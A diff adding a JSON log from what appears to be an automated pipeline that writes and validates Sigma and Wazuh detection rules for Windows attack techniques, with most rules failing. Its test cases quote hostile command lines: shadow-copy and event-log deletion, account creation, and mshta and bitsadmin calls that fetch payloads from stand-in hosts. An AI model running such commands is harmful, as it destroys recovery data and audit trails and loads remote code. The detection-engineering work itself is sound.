@@ -1,0 +1,190 @@
+{
+ "shadow_copy_delete": {
+  "sigma_ok": false,
+  "wazuh_ok": false,
+  "log": [
+   {
+    "stage": "sigma",
+    "attempt": 1,
+    "problems": [
+     "pySigma cannot parse the rule: Sigma tag must start with namespace separated with dot from remaining tag."
+    ]
+   },
+   {
+    "stage": "sigma",
+    "attempt": 2,
+    "problems": [
+     "does NOT match this malicious command line: vssadmin.exe delete shadows /all /quiet",
+     "does NOT match this malicious command line: wmic shadowcopy delete"
+    ]
+   },
+   {
+    "stage": "sigma",
+    "attempt": 3,
+    "problems": [
+     "does NOT match this malicious command line: vssadmin.exe delete shadows /all /quiet"
+    ]
+   }
+  ]
+ },
+ "event_log_clear": {
+  "sigma_ok": false,
+  "wazuh_ok": false,
+  "log": [
+   {
+    "stage": "sigma",
+    "attempt": 1,
+    "problems": [
+     "pySigma cannot parse the rule: Sigma tag must start with namespace separated with dot from remaining tag."
+    ]
+   },
+   {
+    "stage": "sigma",
+    "attempt": 2,
+    "problems": [
+     "logsource must be category: process_creation, product: windows"
+    ]
+   },
+   {
+    "stage": "sigma",
+    "attempt": 3,
+    "problems": [
+     "does NOT match this malicious command line: wevtutil cl Security",
+     "does NOT match this malicious command line: wevtutil.exe clear-log System"
+    ]
+   }
+  ]
+ },
+ "local_user_created": {
+  "sigma_ok": true,
+  "wazuh_ok": false,
+  "log": [
+   {
+    "stage": "sigma",
+    "attempt": 1,
+    "problems": [
+     "wrongly matches this benign command line: net user",
+     "wrongly matches this benign command line: net user j.smith /domain"
+    ]
+   },
+   {
+    "stage": "sigma",
+    "attempt": 2,
+    "problems": []
+   },
+   {
+    "stage": "wazuh",
+    "attempt": 1,
+    "problems": [
+     "the root element must be <rule id=\"100900\" ...>",
+     "level must be a number from 0 to 16, e.g. level=\"10\" (Wazuh has no \"medium\")"
+    ]
+   },
+   {
+    "stage": "wazuh",
+    "attempt": 2,
+    "problems": [
+     "does NOT match this malicious command line: net user helpdesk Winter2026! /add",
+     "does NOT match this malicious command line: C:\\Windows\\system32\\net1 user helpdesk Winter2026! /add"
+    ]
+   },
+   {
+    "stage": "wazuh",
+    "attempt": 3,
+    "problems": [
+     "does NOT match this malicious command line: net user helpdesk Winter2026! /add",
+     "does NOT match this malicious command line: C:\\Windows\\system32\\net1 user helpdesk Winter2026! /add"
+    ]
+   }
+  ]
+ },
+ "mshta_remote": {
+  "sigma_ok": true,
+  "wazuh_ok": false,
+  "log": [
+   {
+    "stage": "sigma",
+    "attempt": 1,
+    "problems": []
+   },
+   {
+    "stage": "wazuh",
+    "attempt": 1,
+    "problems": [
+     "the root element must be <rule id=\"100900\" ...>",
+     "level must be a number from 0 to 16, e.g. level=\"10\" (Wazuh has no \"medium\")"
+    ]
+   },
+   {
+    "stage": "wazuh",
+    "attempt": 2,
+    "problems": [
+     "does NOT match this malicious command line: mshta.exe http://203.0.113.7/update.hta",
+     "does NOT match this malicious command line: \"C:\\Windows\\SysWOW64\\mshta.exe\" https://example.org/a.hta"
+    ]
+   },
+   {
+    "stage": "wazuh",
+    "attempt": 3,
+    "problems": [
+     "does NOT match this malicious command line: mshta.exe http://203.0.113.7/update.hta",
+     "does NOT match this malicious command line: \"C:\\Windows\\SysWOW64\\mshta.exe\" https://example.org/a.hta"
+    ]
+   }
+  ]
+ },
+ "bitsadmin_download": {
+  "sigma_ok": false,
+  "wazuh_ok": false,
+  "log": [
+   {
+    "stage": "sigma",
+    "attempt": 1,
+    "problems": [
+     "pySigma cannot parse the rule: Sigma tag must start with namespace separated with dot from remaining tag."
+    ]
+   },
+   {
+    "stage": "sigma",
+    "attempt": 2,
+    "problems": [
+     "does NOT match this malicious command line: bitsadmin.exe /addfile job1 https://example.org/p.dll C:\\Temp\\p.dll"
+    ]
+   },
+   {
+    "stage": "sigma",
+    "attempt": 3,
+    "problems": [
+     "does NOT match this malicious command line: bitsadmin /transfer job1 /download /priority high http://203.0.113.7/a.exe C:\\Users\\Public\\a.exe"
+    ]
+   }
+  ]
+ },
+ "defender_exclusion": {
+  "sigma_ok": false,
+  "wazuh_ok": false,
+  "log": [
+   {
+    "stage": "sigma",
+    "attempt": 1,
+    "problems": [
+     "pySigma cannot parse the rule: Sigma tag must start with namespace separated with dot from remaining tag."
+    ]
+   },
+   {
+    "stage": "sigma",
+    "attempt": 2,
+    "problems": [
+     "pySigma cannot parse the rule: Sigma tags fields must be a list"
+    ]
+   },
+   {
+    "stage": "sigma",
+    "attempt": 3,
+    "problems": [
+     "pySigma cannot parse the rule: Sigma rule tags must be a list of strings"
+    ]
+   }
+  ]
+ }
+}
